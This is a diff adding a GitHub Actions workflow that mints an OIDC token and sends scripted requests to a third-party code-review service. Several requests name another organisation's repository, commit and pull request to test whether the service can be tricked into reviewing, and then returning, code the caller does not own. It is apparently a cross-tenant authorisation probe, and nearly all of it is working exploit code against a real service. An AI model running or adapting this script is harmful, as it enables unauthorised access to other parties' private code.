@@ -1,0 +1,91 @@
+name: i4838-smuggle4
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    steps:
+      - name: smuggle4
+        env:
+          GITHUB_TOKEN: ${{ github.token }}
+        run: |
+          export ACTIONS_ID_TOKEN_REQUEST_URL ACTIONS_ID_TOKEN_REQUEST_TOKEN
+          python3 - <<'PY'
+          import os, json, base64, urllib.request, urllib.error, time
+          URL='https://actions.macroscope.com/api/v1/github-actions/agent-runs'
+          R='antonyoww/ritual-chain-workshop'
+          OIDC=None
+          def mint():
+              global OIDC
+              u=os.environ['ACTIONS_ID_TOKEN_REQUEST_URL']+'&audience=macroscope'
+              req=urllib.request.Request(u, headers={'Authorization':'Bearer '+os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN'],'User-Agent':'i4838'})
+              with urllib.request.urlopen(req, timeout=30) as r:
+                  OIDC=json.loads(r.read())['value']
+              t=OIDC.split('.')[1]; t+='='*(-len(t)%4)
+              c=json.loads(base64.urlsafe_b64decode(t))
+              print('OIDC_LEN', len(OIDC), 'REPO', c.get('repository'))
+          mint()
+          GH=os.environ.get('GITHUB_TOKEN')
+          def gh(url):
+              h={'User-Agent':'i4838','Accept':'application/vnd.github+json'}
+              if GH: h['Authorization']='Bearer '+GH
+              with urllib.request.urlopen(urllib.request.Request(url,headers=h),timeout=30) as r:
+                  return json.loads(r.read())
+          pr=gh('https://api.github.com/repos/%s/pulls/1'%R)
+          PR=pr['number']; HEAD=pr['head']['sha']; MAIN=pr['base']['sha']
+          print('PR',PR,'HEAD',HEAD,'BASE',MAIN)
+          SEQ=[0]
+          def post(tag, body, timeout=120):
+              data=json.dumps(body).encode()
+              xreq='i4838d-%s-%d-%d'%(tag,int(time.time()*1000),SEQ[0]); SEQ[0]+=1
+              h={'Authorization':'Bearer '+OIDC,'X-Macroscope-Action-Version':'v1','Content-Type':'application/json','Accept':'application/json','User-Agent':'i4838','X-Request-Id':xreq}
+              req=urllib.request.Request(URL,data=data,headers=h,method='POST')
+              try:
+                  with urllib.request.urlopen(req,timeout=timeout) as r: code=r.status; txt=r.read().decode('utf-8','replace'); hs=dict(r.headers)
+              except urllib.error.HTTPError as e: code=e.code; txt=e.read().decode('utf-8','replace'); hs=dict(e.headers)
+              except Exception as e: code=None; txt='ERR '+str(e); hs={}
+              print('RESULT',tag,'CODE',code,'XREQID',xreq,'BODY',txt[:1500].replace('\n',' '))
+              return code,txt,hs
+          def mk(tag, review, extra=None):
+              b={'repository':R,'review':review,'commit':HEAD,'base':MAIN,'idempotencyDiscriminator':'i4838d-%s-%d-%d'%(tag,int(time.time()*1000),SEQ[0]),'pullRequest':PR}
+              if extra: b.update(extra)
+              return b
+          created=[]
+          def create(tag, review, extra=None, agent=False):
+              b=mk(tag,review,extra)
+              if agent: b['agent']='Release Audit'
+              code,txt,hs=post(tag, b)
+              j={}
+              try: j=json.loads(txt)
+              except Exception: pass
+              rid=j.get('runId'); jt=j.get('jobToken')
+              print('RUNID',tag,'rid',rid,'jt_len',len(jt or ''),'keys',list(j.keys())[:8])
+              if rid and jt: created.append([tag,rid,jt])
+          mint()
+          create('g_appr_own', {'kind':'approvability'})
+          create('g_appr_sel_repo_ownpr', {'kind':'approvability','repository':'pingdotgg/t3code'})
+          create('g_appr_sel_full_ownpr', {'kind':'approvability','repository':'pingdotgg/t3code','commit':'ba428302e694472ffb5a04b4981882d96a35a8fd'})
+          create('g_appr_sel_commit_ownpr', {'kind':'approvability','commit':'ba428302e694472ffb5a04b4981882d96a35a8fd'})
+          create('g_appr_sel_foreign_pr', {'kind':'approvability','repository':'pingdotgg/t3code','commit':'ba428302e694472ffb5a04b4981882d96a35a8fd'}, extra={'pullRequest':46069,'base':'af4208eb0a13422ea57bb58032ba99b6670426d4'})
+          create('g_appr_sel_repo_foreign_pr', {'kind':'approvability','repository':'pingdotgg/t3code'}, extra={'pullRequest':46069,'base':'af4208eb0a13422ea57bb58032ba99b6670426d4'})
+          create('g_appr_plain_foreign_pr', {'kind':'approvability'}, extra={'pullRequest':46069,'base':'af4208eb0a13422ea57bb58032ba99b6670426d4'})
+          create('g_cra_sel_full_pr', {'kind':'cra','repository':'pingdotgg/t3code','commit':'ba428302e694472ffb5a04b4981882d96a35a8fd'}, agent=True)
+          for tag,rid,jt in created:
+              end=time.time()+240; n=0
+              while time.time()<end and n<75:
+                  n+=1
+                  req=urllib.request.Request(URL+'/'+rid, headers={'Authorization':'Bearer '+jt,'X-Macroscope-Action-Version':'v1','Accept':'application/json','User-Agent':'i4838','X-Request-Id':'i4838d-poll-%s-%d-%d'%(tag,n,SEQ[0])})
+                  SEQ[0]+=1
+                  try:
+                      with urllib.request.urlopen(req,timeout=30) as r: cc=r.status; bb=r.read().decode('utf-8','replace')
+                  except urllib.error.HTTPError as e: cc=e.code; bb=e.read().decode('utf-8','replace')
+                  except Exception as e: cc=None; bb='ERR '+str(e)
+                  print('STATUS',tag,n,'CODE',cc,'BODY',bb[:4000].replace('\n',' '))
+                  if cc==200 and '"running"' not in bb and 'running' not in bb: break
+                  time.sleep(5)
+          print('DONE')
+          PY
